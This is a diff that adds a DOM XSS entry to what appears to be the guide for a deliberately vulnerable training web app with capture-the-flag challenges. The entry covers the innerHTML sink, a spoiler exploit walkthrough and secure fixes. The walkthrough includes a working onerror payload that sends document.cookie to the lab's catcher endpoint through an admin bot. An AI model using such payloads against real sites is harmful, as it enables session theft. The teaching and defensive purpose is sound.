@@ -37,7 +37,7 @@ Every entry below quotes both versions and explains the difference.
 | 7 | IDOR on orders | `idor-orders` | 1 | [Built](#order-mix-up-idor-orders) |
 | 8 | SQL injection in search | `sqli-search` | 2 | [Built](#search-party-sqli-search) |
 | 9 | Stored XSS in reviews | `xss-stored` | 2 | [Built](#review-bomb-xss-stored) |
-| 10 | DOM XSS in search highlighting | `xss-dom` | 3 | Not built yet |
+| 10 | DOM XSS in search highlighting | `xss-dom` | 3 | [Built](#highlighter-xss-dom) |
 | 11 | Avatar upload bypass | `upload-avatar` | 3 | Not built yet |
 | 12 | JWT none algorithm | `jwt-none` | 2 | Not built yet |
 | 12 | JWT weak secret | `jwt-weak-secret` | 3 | Not built yet |
@@ -714,3 +714,160 @@ it's shown, at the moment it's shown, is the only way to get every case right.
 - **Test for it.** Put a harmless marker like `"><b>x</b>` in every field
   and check where it appears unescaped. Burp Scanner and DOM Invader help, and
   Semgrep has rules for raw template output.
+
+---
+
+## Highlighter (`xss-dom`)
+
+**Category:** Cross-site scripting · **Difficulty:** 3 ·
+**OWASP Top 10:** A03 Injection · **CWE-79:** Improper Neutralization of Input During Web Page Generation (DOM-based)
+
+### 1. The bug in one sentence
+
+Browser JavaScript on the search page copies a word from the URL fragment into
+the page with `innerHTML`, so a crafted link runs the attacker's script for
+whoever opens it, even though the server never sees the malicious part.
+
+### 2. Where it is
+
+- `src/public/js/search-highlight.js`: the `showBanner()` function
+- `src/routes/report.js`: the "Report a problem" page that delivers the link to the admin
+
+### 3. The vulnerable code
+
+```js
+function readHighlightTerm() {
+  const params = new URLSearchParams(location.hash.slice(1));   // the source
+  return params.get('highlight');
+}
+
+// VULNERABLE
+banner.innerHTML = 'Highlighting: <strong>' + term + '</strong>';   // the sink
+```
+
+DOM XSS is described in two parts:
+
+- **The source** is where attacker-controlled data enters the script:
+  `location.hash`, the part of the URL after `#`. Anyone can write a link with
+  any fragment and send it to someone.
+- **The sink** is where that data is used in a dangerous way: `innerHTML`.
+  Assigning a string to `innerHTML` makes the browser **parse it as HTML** and
+  build elements from it, with their attributes and event handlers.
+
+When data flows from a source to a sink without being made safe, you have DOM XSS.
+
+**Why the server can't help.** Look at what the server sends for
+`/search?q=silk#highlight=...`: the HTML is identical whatever the highlight
+says, and fully escaped. Browsers **never send the fragment** to the server.
+It isn't in the request line, so it isn't in Burp's proxy history requests,
+the server's logs or its escaping. The page is safe when it arrives, and the
+page's own script makes it unsafe afterwards.
+
+A detail that trips people up: `<script>` tags inserted with `innerHTML`
+**don't run**. Browsers deliberately skip them. Event handler attributes
+(`onerror`, `onload`, ...) on inserted elements do run.
+
+### 4. Why it happens
+
+- **`innerHTML` is the easy way.** It's the first thing most tutorials show
+  for changing a page, and it works with every normal value.
+- **The URL feels like "our" data.** Front-end developers read `location`,
+  `document.referrer` or `postMessage` data without thinking of them as user input.
+- **Single-page apps** move most rendering into the browser, creating many
+  more sources and sinks, often far from the server-side code that reviewers check.
+- **Other common sinks:** `outerHTML`, `insertAdjacentHTML`, `document.write`,
+  jQuery's `$(html)` and `.html()`, `eval`, `setTimeout('string')`, and
+  assigning `javascript:` URLs to `location` or `href`.
+- **Other common sources:** `location.search`, `location.hash`,
+  `document.referrer`, `window.name`, `postMessage` events and `localStorage`
+  values that other pages wrote.
+
+### 5. How it's exploited
+
+<details>
+<summary>Spoiler: the exploit</summary>
+
+1. Open `/search?q=silk#highlight=silk`. A banner says **Highlighting: silk**.
+2. Test whether the banner treats the word as HTML:
+   `/search?q=silk#highlight=<b>hi</b>`. In vulnerable mode "hi" appears **bold**,
+   so `innerHTML` is involved. (DevTools' Sources tab shows the script, and its
+   comments say exactly what it does.)
+3. `<script>` won't run through `innerHTML`, so use an element with an event handler:
+
+   ```
+   /search?q=silk#highlight=<img src=x onerror="fetch('/catcher/dom?c='+encodeURIComponent(document.cookie))">
+   ```
+
+   Test it in your own browser first: you'll see your own (flagless) request
+   arrive on `/catcher`.
+4. Open **Report a problem** and paste the whole link. The admin bot opens it
+   with the `xss-dom` flag in its readable cookie.
+5. A few seconds later `/catcher` shows `c=flag%3DCOBWEB%7B...%7D` from
+   HeadlessChrome. Decode it and submit the flag.
+
+**With DOM Invader** (in Burp's own browser, under the Burp extension icon):
+turn it on, load the search page, and use its canary. DOM Invader injects a
+unique string into sources such as the fragment and reports which sinks it
+reaches. It will show the canary arriving in `innerHTML`.
+
+</details>
+
+### 6. Impact
+
+The same as any XSS once the script runs: steal readable cookies and tokens,
+act as the victim, read their pages, show fake login forms. The difference is
+**delivery**: the attacker needs the victim to open a link, through phishing,
+a chat message, a link in a forum post, or a feature like "report this page"
+that makes a privileged user open links for a living.
+
+Because the payload lives in the fragment, it also **evades server-side
+defences**: web application firewalls, server logs and server-side scanners
+never see it. In bug bounties, DOM XSS is rated like reflected XSS: usually
+medium, higher when it hits admins or sensitive pages.
+
+### 7. The fix
+
+```js
+// SECURE
+banner.textContent = 'Highlighting: ';
+const strong = document.createElement('strong');
+strong.textContent = term;
+banner.appendChild(strong);
+```
+
+- **`textContent` never parses HTML.** It sets the text inside an element,
+  so `<img src=x onerror=...>` is shown as those characters. The browser
+  doesn't build any element from it, so there's no handler to run.
+- **Elements are built with `createElement`**, so the only HTML structure on
+  the banner is the structure the developer chose.
+
+Secure mode also sends `Content-Security-Policy: script-src 'self'` on the
+search page. The highlight script is still allowed because it's a file from our
+own site, but an injected `onerror="..."` handler is inline code, so the
+browser refuses it even if a sink were missed.
+
+**Why it blocks the attack:** with the same link, the banner reads
+`Highlighting: <img src=x onerror="...">` as plain text. No image is created,
+nothing errors, and nothing reaches the catcher.
+
+### 8. Fixing it in production
+
+- **Prefer safe DOM APIs**: `textContent`, `setAttribute` for non-URL
+  attributes, `createElement` and `append`. Frameworks like React and Vue do
+  this for you when you render `{value}`, so their escape hatches
+  (`dangerouslySetInnerHTML`, `v-html`) are the places to review.
+- **If you genuinely need HTML from a string,** sanitise it first with
+  DOMPurify: `el.innerHTML = DOMPurify.sanitize(html)`.
+- **Turn on Trusted Types.** The CSP directive
+  `require-trusted-types-for 'script'` makes the browser refuse plain strings
+  in sinks like `innerHTML` unless they've passed through a policy you define.
+  It turns a whole class of DOM XSS into errors you can find in testing.
+- **Deploy a strict CSP** with nonces or `'self'`, and no `'unsafe-inline'`.
+- **Validate URLs before using them** in `href`, `src` or `location`:
+  allow only `http:` and `https:` (or relative paths), never `javascript:`.
+- **Find it in review and testing:** search front-end code for the sinks
+  listed above, run Semgrep or ESLint security rules (for example
+  `eslint-plugin-no-unsanitized`), and test with DOM Invader.
+- **Treat "open this link" features carefully.** Admins and support staff who
+  open user-supplied links should do so in an isolated browser profile, and
+  those features deserve extra security review.
